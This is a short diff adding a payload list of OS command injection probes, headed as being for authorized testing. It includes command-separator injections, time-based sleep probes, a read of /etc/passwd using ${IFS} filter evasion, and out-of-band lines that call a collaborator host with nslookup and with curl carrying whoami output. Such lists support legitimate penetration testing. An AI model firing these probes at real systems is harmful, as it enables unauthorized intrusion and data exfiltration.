@@ -1,0 +1,11 @@
+# OS command injection probes (prefer time-based / OOB; authorized testing only)
+; sleep 5
+| sleep 5
+&& sleep 5
+$(sleep 5)
+`sleep 5`
+;nslookup oob.collab.example
+%0a id %0a
+;cat${IFS}/etc/passwd
+| curl http://collab/?x=$(whoami)
+;id;
